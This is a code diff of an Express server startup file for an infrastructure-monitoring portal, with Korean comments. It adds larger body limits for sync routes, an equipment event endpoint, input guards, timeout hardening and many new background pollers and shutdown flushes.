+app.use('/api/central/cvp-l3', BIG_JSON);    // v3.62 — 경로 표(장비당 최대 8000줄) 8대씩은 해제 후 1MB 를 넘는다(413 = 조용한 소실)
+app.use('/api/central/cvp-flow', BIG_JSON);  // v3.62 — 흐름 구간 24개 × 상위 N 190행(+ 장비 합계)은 해제 후 1MB 를 넘을 수 있다(413 = 조용한 소실)
 app.use('/api/central/isidu-data', BIG_JSON);   // v2.736 — 사용자 폴더 수천 개 × 스캔 여러 건(해제 후 1MB 를 넘는다 — 413 은 조용한 소실)
 app.use('/api/central/veeam-run-result', BIG_JSON);   // v2.818 — 세션 묶음(최대 50 × VM 작업 500)은 1mb 기본을 넘을 수 있다 — 413 은 조용한 소실
 app.use('/api/central/veeam-data', BIG_JSON);   // v2.751 — Veeam 서버별 VM 표(5,850 VM 규모면 해제 후 1MB 를 넘을 수 있다 — 413 은 조용한 소실)
@@ -412,9 +486,12 @@ app.use('/api/central/bareos-op-result', BIG_JSON);   // v2.824 — 법인 Direc
 // '현재 사용자' push(v2.520) — 레코드에 계정명 목록이 붙어 대상이 많은 법인은 1MB 기본을 넘을 수
 // 있다. express.json 의 limit 은 **gzip 해제 후 길이**라 gzip 만으로는 413 이 해결되지 않는다.
 app.use('/api/central/curuser', BIG_JSON);
+// 실제 OS 게스트 조회 결과(v3.73) — 엣지 청크는 300레코드 · 700KB 이하지만 기본 1MB(해제 후 길이)와의 여유가 좁다(413 은 재시도되지 않는다).
+app.use('/api/central/os-scan', BIG_JSON);
 // 통신 점검 엣지 보고(v2.552) — 링크 최대 500개 × 단계 6개 상세라 1MB 기본을 넘을 수 있다.
 // 413 은 재시도 대상이 아니라 **그 엣지 측정분의 조용한 전량 소실**이 된다(v2.517 규약).
 app.use('/api/central/link-check', BIG_JSON);
+app.use('/api/central/svc-status', BIG_JSON);   // v3.54 포탈 서비스 상태 — 엣지 측정 보고(대상 수천 개 × 행 · gzip 해제 뒤 1MB 를 넘을 수 있다)
 // ⚠⚠ v2.574 SEC-11 — IP 스캔 결과. 중앙의 `slice(0, 8000)`(`routes/central.js:1336`)은 **파싱 후**라
 //   보호가 되지 않고, 엣지(`agent/ipScanWorker.js:36`)는 자르지 않는다. 실측(실제 레코드 형태
 //   `{ip, openPorts[], services[], hostname}` — `ipam/scan.js:269`, 레코드당 133B):
@@ -428,11 +505,15 @@ app.use('/api/central/idrac-scan-result', BIG_JSON);
 //   (등록 서버 수 비례 — 이 현장 1,135대). 엣지가 gzip 으로 보내도 express.json 의 limit 은 **해제 후 길이**라 함께 올린다.
 app.use('/api/central/gpu-guest-data', BIG_JSON);
 app.use('/api/central/fleet', BIG_JSON);
+app.use('/api/central/focus-mon/sync', BIG_JSON); // v2.976 집중 모니터링 — 끊겼던 동안 쌓인 표본(대상 20 × 최대 10분)이 해제 후 1MB 를 넘을 수 있다(413 = 조용한 소실)
 // v2.613 CONTRACT2613-08(반증): `/api/central/capacity-report`(rows ≤64 — 중앙이 잘라 받는다)·`/api/central/result`(스캔 found[] 뿐,
 //   unreachable·notIdrac 은 개수)는 **작아서 등록하지 않음** — 다음 감사가 같은 후보를 다시 세지 않게 적어 둔다.
 // 대상 가져오기는 XLSX 를 base64 로 실을 수 있어(2,000행 규모 ~1MB 초과 가능) 큰 한도를 준다.
 // 로그 분석 붙여넣기(v2.583) — 폐쇄망 현장이 다른 서버의 journalctl 출력을 붙여넣는다(라우트가 8MB 상한을 다시 건다).
 app.use('/api/admin/log-analysis/paste', BIG_JSON);
+// 7b: 서버 등록 CSV/Excel(파일 4MB → base64 약 5.4MB — 전역 1MB 파서면 413). 세션 풀 · 관리자만(sessionBigBodyAllowed) · 본문 상한은 라우트가 다시 본다.
+app.use('/api/tools/bm-usage/onboard/analyze', BIG_JSON);
+app.use('/api/tools/bm-usage/onboard/apply', BIG_JSON);
 app.use('/api/svcmon/targets/import', BIG_JSON);
 app.use('/api/svcmon/targets/hostmap/parse', BIG_JSON);
 // TRUST_PROXY(v2.428, 구성도 미스매치 #8): 중앙/엣지가 HAProxy·nginx 뒤에 있으면 홉 수(예 1)를 지정 — req.ip 가 X-Forwarded-For 의
@@ -444,7 +525,14 @@ if (process.env.TRUST_PROXY) app.set('trust proxy', /^\d+$/.test(process.env.TRU
 //   먼저 돌아 토큰 없는 요청도 1MB 까지 읽고 파싱했으며 라우트에 적힌 한도는 한 번도 적용되지 않았다. 이 라우터의 POST 는 전부
 //   자기 파서를 갖는다(전역 파서에 기대는 경로 없음). ⚠ 이 줄을 아래로 되돌리지 말 것.
 app.use('/api/collector', collectorRouter);            // token-gated agent export (no user auth)
-app.use(express.json({ limit: '1mb' }));
+// v3.52 물리서버 장애 바로 받기(⑬) — 장비(iDRAC)가 보내는 Redfish 이벤트. 사용자 인증이 없다(주소 비밀 · Context HMAC · 꺼지면 404).
+//   전역 JSON 파서보다 먼저 — 비밀을 본 뒤에만 본문(64KB)을 읽는다(collector 와 같은 이유). ⚠ authMiddleware 를 붙이지 말 것(장비는 세션이 없다).
+app.use('/api/bm-events', bmEventsRouter);
+app.use(express.json({ limit: '1mb', verify: sealScanVerify }));
+// 보안 잔여 11-27 G2 후속 반증 S-3(재현): 비밀 칸(비밀번호 · 토큰 · 키)의 봉인 모양 값(enc$1$…)은 400 — 엣지 자기등록 collectorToken · 범위 admin guestPass 한 줄이
+//   평문 설치 전체의 비밀 저장을 멈췄다(_keyMissing). 전역 파서(+ 위 BIG_JSON) **바로 뒤 · 모든 /api 라우터 앞**이어야 한다 — verify 의 원문 사전 거름이 깨끗한 본문은
+//   순회하지 않는다. 제외 · 근거는 security/sealedInput.js(회귀 test/secResidual1127G2Input.test.js I4 가 이 위치를 고정).
+app.use(sealedInputGuard());
 
 app.use('/api/central', centralRouter);                // token-gated agent<->central (no user auth)
 /*
@@ -526,7 +614,7 @@ app.use((err, req, res, _next) => {
   // 본문 파서(express.json)가 던지는 400/413 은 클라이언트 실수라 사유를 알려주는 편이 낫다.
   const clientFault = status >= 400 && status < 500;
   try {
-    pushLog(status >= 500 ? 'error' : 'warn', `unhandled ${req.method} ${(req.originalUrl || '').split('?')[0]} ${status}: ${err?.stack || err}`);
+    pushLog(status >= 500 ? 'error' : 'warn', `unhandled ${req.method} ${scrubEventPath((req.originalUrl || '').split('?')[0])} ${status}: ${err?.stack || err}`);
   } catch { /* 로깅 실패가 응답을 막지 않게 */ }
   // v2.591(3차 감사 PR-6): 엣지 push 가 **본문 파서 단계**에서 거부되면(413 한도 초과·400 깨진 JSON) 중앙 라우터의 수신 훅까지
   //   가지 못해 거부 기록(ingestReject)에 **아무것도 남지 않았다** — 데이터 흐름 지도·인벤토리 점검이 그 경로를 계속 '정상' 으로
@@ -586,16 +674,21 @@ startLoopLagMonitor(); // 이벤트 루프 지연 계측(additive·no-op-on-fail
 try { pruneHangLog(); } catch { /* hang 로그 보존일 정리(기동 1회) — 실패 무시 */ }
 try { enableSignatureLog(); } catch (e) { console.warn(`[upgrade] 서명 검증 기록을 읽지 못했습니다(${e?.message || e})`); } // v2.736.1: 재시작을 넘어 남긴다
 upgradeManager.start();
+// v3.78: 보안 서비스(별도 프로세스) — 주기 점검(stagger 안)보다 먼저. 길을 정하고(데모면 자식을 띄우고) 1분마다 다시 본다 · 실패해도 포탈 기동은 계속.
+try { startOssecService(); } catch (e) { console.warn(`[ossec] 보안 서비스 기동 준비 실패: ${String(e?.message || e).slice(0, 200)}`); }
+try { startSecfeed(); } catch (e) { console.warn(`[secfeed] 보안 자료 꾸러미 기동 준비 실패: ${String(e?.message || e).slice(0, 200)}`); }
 const stagger = [
   startSelfRegister, // 엣지 자기등록(EDGE_MODE=all) — 중앙 수집 서버 목록에 자동 등록
   startIdracPoller, startIdracScanPoller, startNsxPoller, startAlertEngine, startMetricsSampler, startGpuGuestPoller, startPhysicalGpuPoller,
-  startIpScanPoller, startIpScanAgent, startCollectorPuller, startAgentScanner, startIdracScanWorker, startInventoryPush,
-  startGpuGuestPush, startGpuGuestConfigPull, startUsersConfigPull, startPingWorker, startConfigPush, startFleetPush, startBackupScheduler, startLogPoller, startLogQueryWorker, startCaptureWorker, startCaptureMonitor, startLoginMonitor, startGuestScanScheduler, startOsScanner,
+  startIpScanPoller, startIpamChangeNotify, startIpScanAgent, startCollectorPuller, startAgentScanner, startIdracScanWorker, startInventoryPush,
+  startGpuGuestPush, startGpuGuestConfigPull, startUsersConfigPull, startPingWorker, startConfigPush, startFleetPush, startBackupScheduler, startLogPoller, startLogQueryWorker, startCaptureWorker, startCaptureMonitor, startLoginMonitor, startGuestScanScheduler, startOssecScheduler, startOsScanner,
   startDbSizeSampler, startPingMonitor, startCertMonitor, startDailyReport, startSvcmonPoller,
   startCapacitySampler, startCapacityPush,   // 리소스 적정성 진단 — 로컬 상시 샘플 + (엣지면) 중앙 push
   // 엣지 위임(RMA): 엣지는 결과를 밀어 올리고(push), 중앙은 무보고를 감시한다.
   // 둘 다 재진입 가드가 있고, 조건(CENTRAL_URL·토큰) 미충족이면 스스로 기동하지 않는다.
   startSvcmonPush, startSvcmonConfigPull, startSvcmonSilenceWatch,
+  startSvcmonTrials, // v2.960 시험 점검 엣지 대기 이어 받기(파일에 남은 것만 · 시한이 지났으면 되돌린다) — 없으면 아무것도 하지 않는다
+  startSettingsSyncDetector, // v3.8.0 Monitoring 설정 연동 — 5분마다 설정 카탈로그를 **읽기만** 해 새 항목·주소 변경·사라짐을 센다(네트워크 왕복 0) · 엣지는 기동하지 않는다
   startVmCloneScheduler, // VM 복제(백업식) — 60초 틱, 재진입 가드 + 전역 직렬 실행 큐(runner)
   startVmBackupMail,     // 〃 실패 메일(v2.794) — 1분 틱, 엣지는 기동하지 않는다
   startVmCloneWorker,    // 〃 법인 위임(v2.793) — 엣지가 담당 vCenter 의 잡 정의·작업을 당기고 상태를 올린다. 재진입 가드, CENTRAL_URL 미설정이면 자기기동 안 함
@@ -609,43 +702,70 @@ const stagger = [
   startRehearsal,    // Bareos 복원 검증(v2.862) — 1분 틱 · 기본 꺼짐 · 회차는 보내기 전에 기록 · 엣지는 기동하지 않는다
   startBareosPolicy, // Bareos 정책 수집(v2.839) — 1분 틱 · 정한 시각에 하루 한 번(실패 30분 뒤 · 3번) · 엣지는 기동하지 않는다
   startStoragePoller, startStoragePush, startStorageConfigPull, // 스토리지 모니터링(v2.302) — 전부 재진입 가드, push/pull 은 CENTRAL_URL 미설정 시 자기기동 안 함
+  startNodeLoadPoller, // 〃 아이실론 노드 부하 표본(v2.932) — 수집 주기와 따로(기본 5분·중앙 배포값) · 재진입 가드 · 수집 주기와 장비 점유 공유 · 켜진 아이실론만
   startSanSwitchPoller, startSanSwitchPush, startSanSwitchConfigPull, // SAN 스위치(v2.410) — 동일 규약(재진입 가드 + 적응형 타이머)
+  startStoragePerfNotify, // SAN 스토리지 성능 알림(v2.950) — 포트 사용량 수집 주기(하한 5분)마다 점검 → 전이만 알림(첫 틱은 기준) · 재진입 가드 · 엣지는 기동하지 않음
+  startInspectScheduler, // PowerScale 주간 점검(v2.965) — 매주 정한 요일 · 시각 · 중앙 직접은 바로 · 위임은 엣지 요청 큐 · 놓친 회차는 기록만 · 엣지는 기동하지 않음
+  startStoragePerfReport, // SAN 스토리지 성능 월간 보고서(v2.950) — 1분 틱 · 매달 정한 날 · 시각 · 놓친 회차는 기록만 · 엣지는 기동하지 않음
   startPduPoller, startPduPush, startPduConfigPull, // PDU(v2.424) — 동일 규약(자동 센서 탐지 + 재진입 가드 + 적응형 타이머)
   startCvpPoller, startCvpPush, startCvpConfigPull, // CVP(v2.608) — 기본 꺼짐 · push/pull 은 CENTRAL_URL 미설정이면 자기기동 안 함
+  startCfgBackupWorker, startCfgMail, // CVP 설정 백업(v3.60) — 2분 틱(받을 때인지만 본다) · 재진입 가드 · 메일은 중앙만
+  startL3Push,       // CVP 경로 표(v3.62 ⑭) — 2분 틱 · 엣지면 바뀐 장비 push · 한 시간마다 오래된 줄 정리 · 재진입 가드
+  startFlowWorker,   // CVP 트래픽 흐름(v3.62) — 수신기(꺼짐이면 소켓 없음) + 60초 틱(정리 · 하루 묶음 · 엣지 push) · 재진입 가드
   startSanSwitchPerfPoller, // SAN 포트 사용량(v2.411) — 설정에서 꺼져 있으면 틱만 돌고 아무것도 안 한다
   startSanSwitchPerfPush,   // 〃 엣지→중앙 중계(v2.423) — CENTRAL_URL 미설정이면 자기기동 안 함, 커서 방식
   startRelayCheckPoller,    // HAProxy 경로 점검(v2.429) — 설정 꺼짐이면 틱만 돌고 아무것도 안 함
   startBmstorPoller, // 베어메탈 스토리지(v2.340) — 30초 틱 + 재진입 가드, 등록 0대면 대기
+  startDemoPurgeWatch, // 데모 시드 정리(v3.76.0) — live 면 5초 뒤 · 60초마다(live 구간마다 처음 5번만 실제로 본다) · 데모 표지가 있는 것만 · 데이터 소스를 못 읽으면 지우지 않음 · 감사
+  startRackDemoWatch, // 랙 실장도 데모 원장(2026-12-03) — mock 이면 준비되는 대로 한 번 넣기(20초 · 30분까지 · 빈 원장에만) · 아니면 손대지 않은 데모 원장 정리 한 번
+  startRackMaterialWatch, // 랙 실장도 가림 재료 흡수(2026-11-27) — 60초 틱 + 재진입 가드 · 원장 파일(rack.db)이 있을 때만 · 등록부만 읽는다(네트워크 왕복 0)
   startBmstorHistory, // 〃 12시간 이력(v2.635) — 60초 틱 + 재진입 가드, 슬롯당 1회(부분 합이면 새 수집마다 보강)
   startBmstorWorker, // 〃 폴링 위임 워커(v2.341) — CENTRAL_URL 미설정이면 자기기동 안 함
+  () => startGpuAllocHistory(() => store.get()), // GPU 할당율 일 단위 이력(v2.939) — 기동 2분 뒤 첫 회 · 1시간 · 재진입 가드 · vCenter 왕복 0
   startVmtrackPoller, // VM 수량 추이(v2.345) — 60초 틱, 슬롯(00/12시) 미기록 시에만 수집 + 재진입 가드
+  startSnapHistPoller, // VM 별 스냅샷 이력(v3.26.0) — 60초 틱, 하루 1번(기본 3시 뒤) 미기록 vCenter 만 · 재진입 가드 · vCenter 왕복 없음
   startVmHygieneNotifier, // VM 스냅샷 정책 일일 알림(v2.698) — 10분마다 확인, 설정이 켜졌을 때만 하루 1회
   startVmDnsHistory, // VM DNS 변경 이력(v2.696) — 적응형 타이머(기본 10분) + 재진입 가드, 스냅샷만 비교(vCenter 왕복 0)
   startDirUsageScheduler, // 폴더 사용량 Top-N 리포트(v2.454) — 60초 틱 + 재진입 가드, 설정 꺼짐이면 결과 수거만
   startGuestDiskPoller, // 게스트 디스크 회수 리포트(v2.459) — 60초 틱, opt-in(기본 꺼짐)·주기 경과 시에만 수집 + 재진입 가드
   resumeInstallJobs, // v2.844 Bareos 완전 설치 — 러너 상태 이어 읽기(업로드·중앙 단계 중이던 것은 '끊김' 실패로 — 다시 시도 가능)
+  startSshAccessScheduler, // v3.9.0 SSH 공용 접속 주기 점검(첫 실행 90초 뒤 · 10분마다) — 키 원문 지문 대조 · 받는 곳 · 사용 기록 쓰기
   resumeHostAccessPending, // 호스트 접근 제어(v2.485) — 확정 대기(commit-confirm)가 남아 있으면 기한을 이어받아 자동 되돌림 타이머 재무장
+  startPowerWatch,      // VM 전원 구간(v3.39.0) — 60초 틱, 10분마다 스냅샷 전원 상태 diff 만 기록 + 첫 관측 때 VM 추적 기록으로 소급 + 재진입 가드, vCenter 왕복 없음
+  startOsRecorder,      // 실제 OS 기록(v3.69) — 60초 틱, 스냅샷의 Tools 보고 중 관측 시각이 앞으로 간 VM 만 + 재진입 가드 · 긴급중단 보류 · vCenter 왕복 없음 · 엣지는 기동하지 않는다
   startPowerOffPoller,  // 전원 꺼짐 점검(v2.484) — 60초 틱, 설정 주기(기본 6h) 경과 시 스냅샷의 꺼진 VM 관측 적재 + 재진입 가드, vCenter 왕복 없음
+  startInvArchive,      // 인벤토리 보관(v3.86) — 60초 틱, 스냅샷만 읽음(정상 vCenter 최근본 · 끊김 순간 장애 직전 · 급감 시 급변 직전) + 재진입 가드 · 일 세대는 따로 도는 실행기 · 엣지는 자기기동 안 함
+  startInvLivePush,     // 〃 엣지→중앙 push(v3.86) — 자기 vCenter 실시간 칸 하루 한 번. CENTRAL_URL·pushInvLive 미충족이면 자기기동 안 함
   startGuestDiskPush,   // 〃 엣지→중앙 push(v2.466) — site 모드 vCenter 의 guest.disk 를 엣지가 수집해 중앙에 올림. CENTRAL_URL·pushGuestDisk 미충족이면 자기기동 안 함
   startVmSeriesPoller,  // 실시간 스파이크 수집(v2.510) — 적응형 타이머(기본 50분) + 재진입 가드 + 동시성 4 + 디스크 가드. opt-in(기본 꺼짐). 엣지면 저장 후 중앙 push
   startVmSeriesConfigPull, // 〃 중앙→엣지 설정 pull(v2.510) — CENTRAL_URL 미설정이면 자기기동 안 함
   startCurUserPoller,   // '현재 사용자'(v2.520) — 적응형 타이머(기본 10분) + 재진입 가드 + 동시성 제한. opt-in(기본 꺼짐). 게스트 계정 없이 config.extraConfig 만 읽는다
   startHzSessionPoller, // Horizon 실시간 사용자(v2.525) — 적응형 타이머(기본 5분) + 재진입 가드 + 서버당 시한. opt-in(기본 꺼짐). 기존 horizon.json 자격증명을 재사용한다
   startCurUserConfigPull, // 〃 중앙→엣지 설정 pull(v2.520)
+  startOsScanPush,        // 실제 OS 5단계(v3.73) — 엣지 게스트 조회 결과 push(2분 확인 · 바뀐 것이 있거나 한 시간마다)
+  startOsScanConfigPull,  // 〃 중앙→엣지 게스트 조회 설정 pull(10분)
   // 파트 장애(v2.547) — 엣지는 로컬 스냅샷을 판정해 **장애만** 중앙에 push 하고,
   // 중앙은 직접 수집분 + 엣지 보고를 합쳐 전이(열림/변화/해소)를 계산해 DB 에 남기고 알린다.
   // 둘 다 opt-in/조건부이며(PARTFAULT_ENABLED · CENTRAL_URL) 왜 안 도는지 로그가 말한다.
   startPartFaultPoller, startPartFaultPush, startPartFaultConfigPull, startBmUsageConfigPull,
+  startBmOnboardPull, // 7b 서버 등록 배포(중앙 → 엣지) — CENTRAL_URL 미설정이면 자기기동 안 함
+  startBmMaintPull, // 8a 정비 창 배포(중앙 → 엣지) — CENTRAL_URL 미설정이면 자기기동 안 함
+  startBmFoldersPull, // v2.996 물리서버 폴더 사본(중앙 → 엣지) — CENTRAL_URL 미설정이면 자기기동 안 함
+  startDiskBadJobs, startDiskBadEdge, // 디스크 배드 섹터 이력(v3.8.0) — 자동 점검은 설정에서 켤 때만 · 엣지 워커는 CENTRAL_URL 미설정이면 자기기동 안 함
   startEdgeLogWorker,
   startBmUsagePoller,
   startLinkCheckPoller,
   startLinkCheckWorker,
-  startIsiduPoller, startIsiduPush, startIsiduConfigPull, startIsiduDigest, startIsiduTargetMail, // 아이실론 디렉터리 사용량(v2.736) — 대상이 없으면 틱만 돈다 · push/pull 은 CENTRAL_URL 미설정이면 자기기동 안 함
+  startSvcStatusPoller,
+  startSvcStatusWorker,
+  startIsiduPoller, startIsiduPush, startIsiduConfigPull, startIsiduDigest, startIsiduTargetMail, startIpamReport, startPeriodicReport, // 아이실론 디렉터리 사용량(v2.736) — 대상이 없으면 틱만 돈다 · push/pull 은 CENTRAL_URL 미설정이면 자기기동 안 함
   startGuestPartMail, // 게스트 파티션 사용률 메일(v2.749) — 엣지는 기동하지 않는다 · 메일 설정이 꺼져 있으면 틱만 돈다
   startVeeamPoller, startVeeamPush, startVeeamConfigPull, startVeeamSnapWarmup, startVeeamSnapCollector, startEmPoller, startLicenseWatch, // Veeam 백업 상태(v2.751) — 서버 0대면 틱만 돈다 · push/pull 은 CENTRAL_URL 미설정이면 자기기동 안 함 · 전용 수집기(v2.765)는 로그 수집 주기로 Veeam 계정 이벤트만
   startBareosConfigPull, startBareosOpWorker, // Bareos 법인 Director 엣지 대행(v2.824) — CENTRAL_URL 미설정이면 자기기동 안 함
   startVeeamRunTracker, startVeeamRunWorker, // Backup 백업 실행(v2.818) — 중앙: 세션 추적(20초 · 재진입 가드) · 엣지: 대행 워커(CENTRAL_URL 미설정이면 자기기동 안 함)
+  startFocusMon, startFocusMonWorker, // 집중 모니터링(v2.976) — 수집이 없으면 틱만 돈다(SSH 0) · 엣지 워커는 30초마다 목록만 묻는다
   startXferSpeedPoller, // 법인 간 전송 속도(v2.735) — 적응형 타이머(기본 30분) + 재진입 가드 + 주기 예산. 중앙 전용·opt-in
+  startAssetMail, // 인프라 자산 주간 메일 — 30초 틱 · 중앙 전용 · 기본 꺼짐
   startStorageUsageMail, // 스토리지 사용량 예약 메일(v2.789) — 30초 틱 · 중앙 전용 · 기본 꺼짐(켜지 않으면 할 일 없음)
 ];
 /*
@@ -680,9 +800,10 @@ function wireListener(server, port) {
   //   재연결 churn/죽은 소켓 재사용을 유발 → 75s로 상향.
   // - headersTimeout는 keepAliveTimeout보다 커야 함(Node 권장). requestTimeout은 느린 대용량
   //   업로드가 중간에 끊기지 않도록 넉넉히(0=무제한 대신 명시적 큰 값).
-  server.keepAliveTimeout = Number(process.env.SERVER_KEEPALIVE_MS) || 75_000;
-  server.headersTimeout = Number(process.env.SERVER_HEADERS_TIMEOUT_MS) || 90_000;
-  server.requestTimeout = Number(process.env.SERVER_REQUEST_TIMEOUT_MS) || 600_000;
+  // 55회차 #10: 음수를 주면 헤더 · 요청 시한 검사가 꺼졌다(slowloris 방어) — 양수만(envPositive)
+  server.keepAliveTimeout = envPositive(process.env.SERVER_KEEPALIVE_MS, 75_000);
+  server.headersTimeout = envPositive(process.env.SERVER_HEADERS_TIMEOUT_MS, 90_000);
+  server.requestTimeout = envPositive(process.env.SERVER_REQUEST_TIMEOUT_MS, 600_000);
 
   // listen 오류(포트 충돌/특권포트 등)를 명확히 안내. 특권포트(<1024) EACCES가 흔한 원인.
   server.on('error', (err) => {
@@ -775,8 +896,17 @@ const gracefulExit = (signal, { beforeExit } = {}) => {
   const done = (code) => {
     if (exiting) return;
     exiting = true;
-    closeCsvLogAsync(2000).catch(() => {}).finally(() => {
+    // v3.78: 데모용 보안 서비스 자식(있으면)도 함께 끝낸다 — SIGTERM 후 1.5초(DB 를 닫고 소켓을 치운다), 넘으면 SIGKILL. systemd 단위면 할 일 없음.
+    Promise.all([closeCsvLogAsync(2000).catch(() => {}), stopOssecService({ waitMs: 1500 }).catch(() => {})]).finally(() => {
       svcmonShutdown();
+      // v2.964: Ping 연속 측정 — 진행 중이던 요약 창을 버리지 않고 쓴다(DB 가 열려 있으면 동기 쓰기).
+      try { stopPingMonitor(); } catch (e) { console.warn(`[shutdown] Ping 모니터 정지 실패: ${e?.message || e}`); }
+      // v2.976: 집중 모니터링 — 열린 분을 닫아 DB 에 쓴다(이미 열린 DB 일 때만 · 동기). 엣지 워커는 수집기를 닫는다.
+      try { stopFocusMonWorker(); stopFocusMon(); } catch (e) { console.warn(`[shutdown] 집중 모니터링 정지 실패: ${e?.message || e}`); }
+      // v3.9.0: SSH 키 사용 기록 — 메모리에 모아 30초 뒤 쓰므로 종료 직전 남은 것을 쓴다(동기 · 작다).
+      try { flushKeyUsage(); } catch (e) { console.warn(`[shutdown] 키 사용 기록 쓰기 실패: ${e?.message || e}`); }
+      // 2026-11-27(7회차 R7-1): 랙 가림 재료 — 파일 쓰기가 밀린 값(메모리에만 있다)을 쓴다. 조각마다 잠금을 1.5초까지 기다린다(유예 안쪽 · 못 쓰면 경고).
+      try { flushRackMaskOnExit(); } catch (e) { console.warn(`[shutdown] 랙 가림 재료 쓰기 실패: ${e?.message || e}`); }
       for (const h of exitHooks) { try { h(); } catch (e) { console.warn(`[shutdown] 종료 훅 실패: ${e?.message || e}`); } }
       process.exit(code);
     });
